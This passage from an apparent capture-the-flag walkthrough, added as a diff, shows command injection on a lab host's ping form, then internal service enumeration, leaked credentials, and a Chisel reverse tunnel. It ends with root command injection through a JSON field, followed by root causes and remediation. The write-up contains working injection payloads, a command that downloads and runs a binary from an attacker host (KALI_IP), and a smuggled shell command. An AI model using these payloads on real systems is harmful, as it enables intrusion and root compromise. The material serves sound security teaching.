@@ -1,0 +1,129 @@
+The response includes `web`, confirming OS command injection through a shell-backed ping command.
+
+Read the user flag:
+
+```text
+127.0.0.1; cat /home/web/user.txt
+```
+
+## 3. Enumerate internal services
+
+Use the same form to inspect listening services:
+
+```text
+127.0.0.1; ss -lntp
+```
+
+Important loopback services include:
+
+| Port | Service |
+|---:|---|
+| 3000 | Watchtower console |
+| 8080 | Apache / FreePBX |
+| 9000 | Root automation worker |
+
+Query Watchtower:
+
+```text
+127.0.0.1; curl -s http://127.0.0.1:3000/api/config
+```
+
+The response discloses the UCP credentials and the automation endpoint:
+
+```text
+Username: FreePBXUCPTemplateCreator
+Password: St4yN0t1c3d_2026
+Automation endpoint: http://127.0.0.1:9000
+```
+
+Check the automation API:
+
+```text
+127.0.0.1; curl -s http://127.0.0.1:9000/health
+```
+
+It documents `POST /jobs/export`, requires a Bearer token, and runs as `root`.
+
+## 4. Tunnel internal services
+
+On Kali, install Chisel and start the reverse server:
+
+```bash
+sudo apt update
+sudo apt install chisel
+chisel server -p 9999 --reverse
+```
+
+Host the Chisel binary:
+
+```bash
+mkdir -p ~/chisel-share
+cp "$(which chisel)" ~/chisel-share/chisel
+cd ~/chisel-share
+python3 -m http.server 8000
+```
+
+Submit this through the vulnerable website field:
+
+```text
+127.0.0.1; curl -o /tmp/chisel http://KALI_IP:8000/chisel; chmod +x /tmp/chisel; /tmp/chisel client KALI_IP:9999 R:8080:127.0.0.1:8080 R:9000:127.0.0.1:9000
+```
+
+Verify that the Chisel server reports both reverse remotes. Then open:
+
+```text
+http://127.0.0.1:8080/ucp/
+```
+
+## 5. Recover the automation key
+
+Log in with the leaked UCP credentials. Add/open the **Voicemail** widget. The inbox contains a message whose caller ID reveals:
+
+```text
+Automation Key cc_auto_7b3f9a1c4e0d2f6a
+```
+
+Test the documented export job from Kali:
+
+```bash
+curl -i -s -X POST http://127.0.0.1:9000/jobs/export \
+  -H "Authorization: Bearer cc_auto_7b3f9a1c4e0d2f6a" \
+  -H "Content-Type: application/json" \
+  -d '{"report":"test"}'
+```
+
+The response reveals that `report` is inserted into a shell command similar to:
+
+```text
+tar czf /var/automation/exports/<report>.tgz /var/automation/data
+```
+
+## 6. Root command injection
+
+Terminate the archive filename, append a command, and comment out the remaining suffix:
+
+```bash
+curl -i -s -X POST http://127.0.0.1:9000/jobs/export \
+  -H "Authorization: Bearer cc_auto_7b3f9a1c4e0d2f6a" \
+  -H "Content-Type: application/json" \
+  -d '{"report":"x.tgz /var/automation/data; cat /root/root.txt #"}'
+```
+
+The root worker executes `cat /root/root.txt` as root and returns the flag in the JSON response.
+
+## Root causes
+
+- `/internal/netcheck` passes user input to `subprocess.run(..., shell=True)`.
+- Loopback-only services are reachable after gaining command execution.
+- Watchtower exposes sensitive credentials through `/api/config`.
+- UCP uses default template credentials and exposes voicemail data.
+- The root automation worker interpolates `report` into a shell command.
+
+## Remediation
+
+- Never concatenate user input into shell commands; use argument arrays and strict host validation.
+- Bind internal services with authentication and least privilege.
+- Remove default credentials and rotate exposed secrets.
+- Treat voicemail and operational dashboards as sensitive data.
+- Replace shell-based archive creation with a safe library/API and allowlist report names.
+
